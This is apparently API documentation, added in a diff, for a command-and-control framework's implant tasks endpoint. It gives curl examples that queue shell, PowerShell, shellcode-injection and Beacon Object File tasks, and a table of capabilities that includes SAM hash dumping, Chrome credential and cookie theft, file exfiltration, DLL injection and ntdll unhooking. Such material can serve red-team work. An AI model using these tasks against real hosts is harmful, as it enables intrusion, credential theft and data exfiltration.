@@ -1,0 +1,191 @@
+---
+title: "Tasks API: create and view implant tasks"
+description: "Create tasks for implants via POST /api/implants/{id}/tasks and retrieve results with GET /api/implants/{id}/tasks. Task output is base64 encoded."
+---
+
+Tasks are commands queued for an implant to execute on its next beacon. When the implant checks in, it pulls any pending tasks, executes them, and posts results back to the server. The tasks API lets you create tasks, pass arguments and binary payloads, and retrieve results including base64-encoded output.
+
+## GET /api/implants/{id}/tasks
+
+Return all tasks associated with a given implant, ordered by creation time.
+
+<ParamField path="id" type="string" required>
+  UUID (or unique prefix) of the implant.
+</ParamField>
+
+**Response**
+
+An array of task objects.
+
+<ResponseField name="id" type="string">
+  UUID of the task.
+</ResponseField>
+
+<ResponseField name="implant_id" type="string">
+  UUID of the implant this task belongs to.
+</ResponseField>
+
+<ResponseField name="type" type="string">
+  Task type string (see task types table below).
+</ResponseField>
+
+<ResponseField name="args" type="string">
+  JSON-encoded argument list for the task.
+</ResponseField>
+
+<ResponseField name="status" type="string">
+  Current task status: `pending`, `running`, `complete`, or `error`.
+</ResponseField>
+
+<ResponseField name="output" type="string">
+  Base64-encoded task output. Empty string if no output has been produced yet.
+</ResponseField>
+
+<ResponseField name="error" type="string">
+  Error message if the task failed. Empty string on success.
+</ResponseField>
+
+<ResponseField name="created" type="string">
+  RFC 3339 timestamp when the task was created.
+</ResponseField>
+
+<ResponseField name="completed" type="string">
+  RFC 3339 timestamp when the task completed. Omitted if the task has not yet completed.
+</ResponseField>
+
+<Note>
+  `output` is always base64-encoded regardless of content type. Decode it before display: `echo "<output>" | base64 -d`.
+</Note>
+
+```bash
+curl -b cookies.txt http://localhost:9000/api/implants/550e8400/tasks
+```
+
+## POST /api/implants/{id}/tasks
+
+Queue a new task for the implant to execute on its next beacon.
+
+<ParamField path="id" type="string" required>
+  UUID (or unique prefix) of the implant.
+</ParamField>
+
+**Request body**
+
+<ParamField body="type" type="string" required>
+  Task type. See the task types table below for all valid values.
+</ParamField>
+
+<ParamField body="args" type="array">
+  List of string arguments for the task. Interpretation depends on the task type.
+</ParamField>
+
+<ParamField body="data" type="bytes">
+  Binary payload for tasks that require one (shellcode, DLL, PE, upload data). Transmitted as base64 in JSON.
+</ParamField>
+
+**Response**
+
+The newly created task object as stored in the database.
+
+**Error responses**
+
+| Status | Condition |
+|---|---|
+| `400 Bad Request` | Request body is not valid JSON |
+| `500 Internal Server Error` | Database error creating the task |
+
+### curl examples
+
+```bash
+# Shell command via cmd.exe
+curl -b cookies.txt -X POST http://localhost:9000/api/implants/550e8400/tasks \
+  -H "Content-Type: application/json" \
+  -d '{"type": "shell", "args": ["whoami /all"]}'
+
+# PowerShell command
+curl -b cookies.txt -X POST http://localhost:9000/api/implants/550e8400/tasks \
+  -H "Content-Type: application/json" \
+  -d '{"type": "powershell", "args": ["Get-Process | Select-Object Name,Id"]}'
+
+# Execute shellcode (indirect injection)
+curl -b cookies.txt -X POST http://localhost:9000/api/implants/550e8400/tasks \
+  -H "Content-Type: application/json" \
+  -d '{"type": "execute", "args": ["{\"method\":\"indirect\"}"], "data": "<base64-shellcode>"}'
+
+# Run a BOF from the server's BOFs/ directory
+curl -b cookies.txt -X POST http://localhost:9000/api/implants/550e8400/tasks \
+  -H "Content-Type: application/json" \
+  -d '{"type": "bof", "args": ["{\"url\":\"http://localhost:9000/api/bofs/whoami.o\"}"]}'
+
+# Change sleep interval to 30 seconds with 10% jitter
+curl -b cookies.txt -X POST http://localhost:9000/api/implants/550e8400/tasks \
+  -H "Content-Type: application/json" \
+  -d '{"type": "sleep", "args": ["30", "10"]}'
+```
+
+## PATCH /api/tasks/{id}/args
+
+Update the argument list of an existing task. This is used by the web panel to support interactive argument input for BOF tasks before they are picked up by the implant.
+
+<ParamField path="id" type="string" required>
+  UUID of the task to update.
+</ParamField>
+
+**Request body**
+
+<ParamField body="args" type="array" required>
+  Replacement argument list. Replaces the task's existing `args` in full.
+</ParamField>
+
+**Response**
+
+```json
+{ "success": true, "data": { "status": "ok" } }
+```
+
+```bash
+curl -b cookies.txt -X PATCH http://localhost:9000/api/tasks/<task-id>/args \
+  -H "Content-Type: application/json" \
+  -d '{"args": ["arg1", "arg2"]}'
+```
+
+## Task types
+
+All valid task type values, sourced from `shared/proto/types.go`:
+
+| Type | Description |
+|---|---|
+| `shell` | Execute a command via `cmd.exe /c` |
+| `powershell` | Execute a PowerShell command |
+| `upload` | Upload a file to the remote host (requires `data`) |
+| `download` | Download a file from the remote host |
+| `cd` | Change the working directory |
+| `pwd` | Print the current working directory |
+| `ls` | List directory contents |
+| `cat` | Read a file |
+| `mkdir` | Create a directory |
+| `rm` | Remove a file or directory |
+| `ps` | List running processes |
+| `kill` | Kill a process by PID |
+| `whoami` | Get current user information |
+| `env` | List environment variables |
+| `sleep` | Update the beacon sleep interval and jitter |
+| `exit` | Terminate the implant process |
+| `execute` | Execute shellcode (requires `data`) |
+| `load_dll` | Reflective DLL injection (requires `data`) |
+| `load_pe` | Reflective PE load (requires `data`) |
+| `inject_dll` | Inject a DLL into a remote process (requires `data`) |
+| `bof` | Execute a Beacon Object File |
+| `hashdump` | Dump SAM/SYSTEM hashes |
+| `chrome` | Extract Chrome credentials and cookies |
+| `exfil` | Exfiltrate a file to the server |
+| `unhook` | Unhook `ntdll.dll` in the current process |
+
+## Task status values
+
+| Status | Meaning |
+|---|---|
+| `pending` | Task has been created and is waiting for the implant to pick it up |
+| `running` | Implant has acknowledged the task and is executing it |
+| `complete` | Task finished successfully; output is available |
+| `error` | Task encountered an error; see the `error` field for details |
